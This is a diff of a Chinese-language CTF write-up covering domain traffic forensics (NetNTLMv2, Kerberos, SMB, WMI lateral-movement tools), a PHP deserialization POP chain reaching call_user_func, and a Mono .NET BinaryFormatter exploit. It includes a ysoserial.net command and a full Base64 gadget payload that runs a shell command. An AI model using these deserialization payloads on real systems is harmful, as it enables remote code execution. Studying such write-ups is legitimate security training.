@@ -13,9 +13,19 @@ tocOpen: true
 
 ## SU_AD
 
+### 解题思路
+
+先从 NetNTLMv2 认证恢复口令，再用 keytab 解密 Kerberos 流量，依次追踪 SharpADWS、PsExec 和 WMI 留下的操作，最后还原脚本与压缩包中的线索。
+
+### 原理分析
+
+各阶段的线索是相互依赖的：认证响应帮助恢复用户口令；口令可用于派生 Kerberos 密钥；拿到对应会话密钥后才能继续查看受保护的 SMB 和远程执行流量。下面按流量中使用的工具分别分析。
+
+### 利用与验证
+
 这道题围绕域流量取证展开：从 NetNTLMv2 认证恢复用户口令，再解密 Kerberos、SMB 和 WMI 流量。
 
-### SharpADWS
+#### SharpADWS
 
 分析 [@whoami](https://whoamianony.top/) 的 SharpADWS 工具在流量中的表现。
 
@@ -210,7 +220,7 @@ SharpADWS 项目本身没有这个强制改密操作，此处是我手动实现�
 
 ![SU_AD 流量分析截图 7](figure-07.png)
 
-### Psexec-kerbero
+#### Psexec-kerbero
 
 Impacket 我只能说伟大，无需多言！
 
@@ -253,7 +263,7 @@ if __name__ == '__main__':
 
 ![SU_AD 流量分析截图 14](figure-14.png)
 
-### wmiexec-Pro
+#### wmiexec-Pro
 
 接下来分析 wmiexec-Pro 产生的横向移动流量。
 
@@ -302,7 +312,13 @@ print(PFdUCUBuebAkdpolqLKtaWRPdRgMinr)
 
 ## SU_POP
 
-### 反序列化入口与利用链
+### 解题思路
+
+从 `ser` 参数的 PHP 反序列化入手，寻找能在析构时自动调用的方法，再把可控对象依次串到 `call_user_func`。
+
+### 原理分析
+
+#### 反序列化入口与利用链
 
 题目通过 `ser` 查询参数接收 Base64 编码的序列化数据，解码后直接调用 `unserialize`。利用入口是 `React\Promise\Internal\RejectedPromise`，通过 Composer 的 `Pool` 和 CakePHP 的 `MapReduce` 将可控参数传给 `call_user_func`。
 
@@ -311,6 +327,8 @@ print(PFdUCUBuebAkdpolqLKtaWRPdRgMinr)
 想出一道框架 POP 链挖掘题时，我发现 PHPGGC 中的 CakePHP 链很久没有更新，于是尝试寻找新的利用链。
 
 比赛后看了其他题解，发现大家选用的入口都是 `RejectedPromise` 类。
+
+### 利用与验证
 
 下面是我使用的 Payload。
 
@@ -405,9 +423,19 @@ namespace React\Promise\Internal {
 
 ## SU_DOTNET
 
+### 解题思路
+
+先确认题目运行在 Mono，再使用支持该环境的 gadget 生成序列化数据，放入 `PropertyGrid` 接收的 JSON 中触发。
+
+### 原理分析
+
+这里有两层处理：JSON 负责构造包含 `SerializedValue` 的对象，危险操作发生在随后读取该值并触发 `BinaryFormatter` 反序列化时。具体链是否可用取决于 Mono 实现和依赖版本。
+
+### 利用与验证
+
 这道题将 JSON 反序列化与 `BinaryFormatter` 利用链结合起来。解题时需要注意运行环境是 Mono：它对 .NET Framework 的实现与原版存在差异，因此并非所有 .NET 反序列化链都能直接使用。
 
-### 生成 Mono 利用链
+#### 生成 Mono 利用链
 
 利用链可以使用 [ysoserial.net](https://github.com/pwntester/ysoserial.net) 生成。原题测试时，最新版生成 `TypeConfuseDelegateMono` 链会报错；[v1.32](https://github.com/pwntester/ysoserial.net/releases/download/v1.32/ysoserial-1.32.zip) 可以正常生成。下面的示例生成执行 `touch /tmp/pwn-windows` 的 Base64 数据：
 
@@ -416,7 +444,7 @@ C:\Users\29217\Downloads\Compressed\ysoserial-1.32\Release\ysoserial.exe  -f bin
 AAEAAAD/////AQAAAAAAAAAMAgAAAElTeXN0ZW0sIFZlcnNpb249NC4wLjAuMCwgQ3VsdHVyZT1uZXV0cmFsLCBQdWJsaWNLZXlUb2tlbj1iNzdhNWM1NjE5MzRlMDg5BQEAAACEAVN5c3RlbS5Db2xsZWN0aW9ucy5HZW5lcmljLlNvcnRlZFNldGAxW1tTeXN0ZW0uU3RyaW5nLCBtc2NvcmxpYiwgVmVyc2lvbj00LjAuMC4wLCBDdWx0dXJlPW5ldXRyYWwsIFB1YmxpY0tleVRva2VuPWI3N2E1YzU2MTkzNGUwODldXQQAAAAFQ291bnQIQ29tcGFyZXIHVmVyc2lvbgVJdGVtcwADAAYIjQFTeXN0ZW0uQ29sbGVjdGlvbnMuR2VuZXJpYy5Db21wYXJpc29uQ29tcGFyZXJgMVtbU3lzdGVtLlN0cmluZywgbXNjb3JsaWIsIFZlcnNpb249NC4wLjAuMCwgQ3VsdHVyZT1uZXV0cmFsLCBQdWJsaWNLZXlUb2tlbj1iNzdhNWM1NjE5MzRlMDg5XV0IAgAAAAIAAAAJAwAAAAIAAAAJBAAAAAQDAAAAjQFTeXN0ZW0uQ29sbGVjdGlvbnMuR2VuZXJpYy5Db21wYXJpc29uQ29tcGFyZXJgMVtbU3lzdGVtLlN0cmluZywgbXNjb3JsaWIsIFZlcnNpb249NC4wLjAuMCwgQ3VsdHVyZT1uZXV0cmFsLCBQdWJsaWNLZXlUb2tlbj1iNzdhNWM1NjE5MzRlMDg5XV0BAAAAC19jb21wYXJpc29uAyJTeXN0ZW0uRGVsZWdhdGVTZXJpYWxpemF0aW9uSG9sZGVyCQUAAAARBAAAAAIAAAAGBgAAABAvdG1wL3B3bi13aW5kb3dzBgcAAAAFdG91Y2gEBQAAACJTeXN0ZW0uRGVsZWdhdGVTZXJpYWxpemF0aW9uSG9sZGVyAwAAAAhEZWxlZ2F0ZQdtZXRob2QwB21ldGhvZDEDAwMwU3lzdGVtLkRlbGVnYXRlU2VyaWFsaXphdGlvbkhvbGRlcitEZWxlZ2F0ZUVudHJ5L1N5c3RlbS5SZWZsZWN0aW9uLk1lbWJlckluZm9TZXJpYWxpemF0aW9uSG9sZGVyL1N5c3RlbS5SZWZsZWN0aW9uLk1lbWJlckluZm9TZXJpYWxpemF0aW9uSG9sZGVyCQgAAAAJCQAAAAkJAAAABAgAAAAwU3lzdGVtLkRlbGVnYXRlU2VyaWFsaXphdGlvbkhvbGRlcitEZWxlZ2F0ZUVudHJ5BwAAAAR0eXBlCGFzc2VtYmx5BnRhcmdldBJ0YXJnZXRUeXBlQXNzZW1ibHkOdGFyZ2V0VHlwZU5hbWUKbWV0aG9kTmFtZQ1kZWxlZ2F0ZUVudHJ5AQECAQEBAzBTeXN0ZW0uRGVsZWdhdGVTZXJpYWxpemF0aW9uSG9sZGVyK0RlbGVnYXRlRW50cnkGCgAAALACU3lzdGVtLkZ1bmNgM1tbU3lzdGVtLlN0cmluZywgbXNjb3JsaWIsIFZlcnNpb249NC4wLjAuMCwgQ3VsdHVyZT1uZXV0cmFsLCBQdWJsaWNLZXlUb2tlbj1iNzdhNWM1NjE5MzRlMDg5XSxbU3lzdGVtLlN0cmluZywgbXNjb3JsaWIsIFZlcnNpb249NC4wLjAuMCwgQ3VsdHVyZT1uZXV0cmFsLCBQdWJsaWNLZXlUb2tlbj1iNzdhNWM1NjE5MzRlMDg5XSxbU3lzdGVtLkRpYWdub3N0aWNzLlByb2Nlc3MsIFN5c3RlbSwgVmVyc2lvbj00LjAuMC4wLCBDdWx0dXJlPW5ldXRyYWwsIFB1YmxpY0tleVRva2VuPWI3N2E1YzU2MTkzNGUwODldXQYLAAAAS21zY29ybGliLCBWZXJzaW9uPTQuMC4wLjAsIEN1bHR1cmU9bmV1dHJhbCwgUHVibGljS2V5VG9rZW49Yjc3YTVjNTYxOTM0ZTA4OQoGDAAAAElTeXN0ZW0sIFZlcnNpb249NC4wLjAuMCwgQ3VsdHVyZT1uZXV0cmFsLCBQdWJsaWNLZXlUb2tlbj1iNzdhNWM1NjE5MzRlMDg5Bg0AAAAaU3lzdGVtLkRpYWdub3N0aWNzLlByb2Nlc3MGDgAAAAVTdGFydAkPAAAABAkAAAAvU3lzdGVtLlJlZmxlY3Rpb24uTWVtYmVySW5mb1NlcmlhbGl6YXRpb25Ib2xkZXIHAAAABE5hbWUMQXNzZW1ibHlOYW1lCUNsYXNzTmFtZQlTaWduYXR1cmUKU2lnbmF0dXJlMgpNZW1iZXJUeXBlEEdlbmVyaWNBcmd1bWVudHMBAQEBAQADCA1TeXN0ZW0uVHlwZVtdCQ4AAAAJDAAAAAkNAAAABhMAAAA+U3lzdGVtLkRpYWdub3N0aWNzLlByb2Nlc3MgU3RhcnQoU3lzdGVtLlN0cmluZywgU3lzdGVtLlN0cmluZykGFAAAAD5TeXN0ZW0uRGlhZ25vc3RpY3MuUHJvY2VzcyBTdGFydChTeXN0ZW0uU3RyaW5nLCBTeXN0ZW0uU3RyaW5nKQgAAAAKAQ8AAAAIAAAACQoAAAAJCwAAAAoJDAAAAAkNAAAACQ4AAAAKCw==
 ```
 
-### 构造 JSON
+#### 构造 JSON
 
 将生成的数据放入 `Evil` 对象的 `SerializedValue`，并通过 `PropertyGrid` 的 `SelectedObjects` 传入。完整示例如下：
 
